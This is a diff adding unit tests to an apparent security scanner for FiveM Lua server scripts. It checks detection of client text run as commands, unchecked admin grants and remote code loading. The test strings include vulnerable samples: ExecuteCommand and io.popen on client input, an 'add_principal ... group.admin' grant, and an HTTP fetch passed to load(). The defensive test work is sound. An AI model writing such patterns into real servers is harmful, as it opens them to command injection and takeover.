@@ -77,6 +77,50 @@ test('fxmanifest: server, shared and client files are told apart', () => {
   assert.deepEqual(m.client, ['client.lua']);
 });
 
+// ---------- numbers and permission checks clear code-from-client ----------
+const rules = src => analyzeSource(src, 't.lua').findings.map(f => `${f.rule}@${f.line}`);
+const ev = body => `RegisterNetEvent('t:run', function(target, msg)\n${body}\nend)\n`;
+
+test('tonumber / math.floor / math.tointeger values cannot inject command or SQL text', () => {
+  assert.deepEqual(rules(ev("    ExecuteCommand('kick ' .. tonumber(target))")), []);
+  assert.deepEqual(rules(ev("    ExecuteCommand(('setbucket %s 1'):format(math.floor(target)))")), []);
+  assert.deepEqual(rules(ev("    local id = math.tointeger(target)\n    ExecuteCommand('kick ' .. id)")), []);
+  assert.deepEqual(rules(ev("    MySQL.query('SELECT * FROM users WHERE id = ' .. tonumber(target))")), []);
+});
+
+test('text that is not turned into a number is still flagged', () => {
+  assert.deepEqual(rules(ev("    ExecuteCommand('say ' .. tostring(msg))")), ['code-from-client@2']);
+  assert.deepEqual(rules(ev("    ExecuteCommand('kick ' .. tonumber(target) .. ' ' .. msg)")), ['code-from-client@2']);
+});
+
+test('an early-return permission check, or a permission block, clears code-from-client', () => {
+  assert.deepEqual(rules(ev("    if not IsPlayerAceAllowed(source, 'cmd') then return end\n    ExecuteCommand(msg)")), []);
+  assert.deepEqual(rules(ev("    if IsPlayerAceAllowed(source, 'cmd') == false then return end\n    ExecuteCommand(msg)")), []);
+  assert.deepEqual(rules(ev("    if IsPlayerAceAllowed(source, 'cmd') then\n        ExecuteCommand(msg)\n    end")), []);
+});
+
+test('a permission check after the call, or one that does not return, does not clear it', () => {
+  assert.deepEqual(rules(ev("    ExecuteCommand(msg)\n    if not IsPlayerAceAllowed(source, 'cmd') then return end")), ['code-from-client@2']);
+  assert.deepEqual(rules(ev("    if not IsPlayerAceAllowed(source, 'cmd') then print('no') end\n    ExecuteCommand(msg)")), ['code-from-client@3']);
+  assert.deepEqual(rules(ev("    if IsPlayerAceAllowed(source, 'cmd') then print('ok') end\n    ExecuteCommand(msg)")), ['code-from-client@3']);
+});
+
+// ---------- one finding per line ----------
+test('two rules on one line give one finding, the most specific, naming the other', () => {
+  const a = analyzeSource(ev("    ExecuteCommand('add_principal identifier.' .. target .. ' group.admin')"), 'a.lua');
+  assert.deepEqual(a.findings.map(f => f.rule), ['unchecked-admin-grant']);
+  assert.match(a.findings[0].message, /Also on this line: client text runs as a command or code\./);
+  assert.equal(a.handlers[0].findings.length, 0); // the dropped code-from-client is gone from the handler too
+
+  const blob = Buffer.from("print('fake')\n".repeat(50)).toString('base64');
+  const b = analyzeSource(`PerformHttpRequest('https://example.invalid', function(_, body)\n    load('${blob}' .. body)()\nend)\n`, 'b.lua');
+  assert.deepEqual(b.findings.map(f => f.rule), ['remote-code-load']);
+  assert.match(b.findings[0].message, /Also on this line: hidden code is run\./);
+
+  const c = analyzeSource(ev('    io.popen(msg)'), 'c.lua');
+  assert.deepEqual(c.findings.map(f => f.rule), ['code-from-client']);
+});
+
 test('every rule has a title and a valid severity', () => {
   for (const [id, r] of Object.entries(RULES)) {
     assert.ok(r.title, `${id} has no title`);
